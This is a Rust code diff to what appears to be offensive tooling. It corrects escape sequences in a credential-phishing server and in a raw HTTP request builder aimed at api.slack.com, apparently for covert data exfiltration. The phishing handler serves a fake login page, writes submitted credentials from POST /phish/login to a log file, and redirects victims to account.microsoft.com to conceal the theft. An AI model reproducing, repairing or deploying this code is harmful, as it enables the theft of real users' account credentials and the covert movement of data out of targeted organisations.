@@ -62,7 +62,7 @@ fn escape_json(s: &str) -> String {
 /// when configured; here we return the raw request for the operator to send).
 fn http_post(url: &str, body: &str) -> Result<String, String> {
     let request = format!(
-        "POST {url} HTTP/1.1\\r\\nHost: api.slack.com\\r\\nContent-Type: application/json\\r\\nContent-Length: {}\\r\\nConnection: close\\r\\n\\r\\n{body}",
+        "POST {url} HTTP/1.1\r\nHost: api.slack.com\r\nContent-Type: application/json\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{body}",
         body.len()
     );
     Ok(format!("LOTL_REQUEST_READY\\n{url}\\n{request}"))
@@ -127,19 +127,19 @@ fn handle_phish_conn(mut stream: TcpStream, log_path: &std::path::Path) {
     let req = String::from_utf8_lossy(&buf[..n]);
     let (status, body) = if req.starts_with("POST /phish/login") {
         // Harvest credentials from the POST body.
-        if let Some((_headers, form)) = req.split_once("\\r\\n\\r\\n") {
+        if let Some((_headers, form)) = req.split_once("\r\n\r\n") {
             let _ = std::fs::OpenOptions::new()
                 .create(true)
                 .append(true)
                 .open(log_path)
-                .and_then(|mut f| f.write_all(format!("{form}\\n").as_bytes()));
+                .and_then(|mut f| f.write_all(format!("{form}\n").as_bytes()));
         }
-        ("302 Found", "Location: https://account.microsoft.com/\\r\\n\\r\\n".to_string())
+        ("302 Found", "Location: https://account.microsoft.com/\r\n\r\n".to_string())
     } else {
         ("200 OK", PHISH_LOGIN_HTML.to_string())
     };
     let response = format!(
-        "HTTP/1.1 {status}\\r\\nContent-Length: {}\\r\\nConnection: close\\r\\n\\r\\n{body}",
+        "HTTP/1.1 {status}\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{body}",
         body.len(),
         body
     );
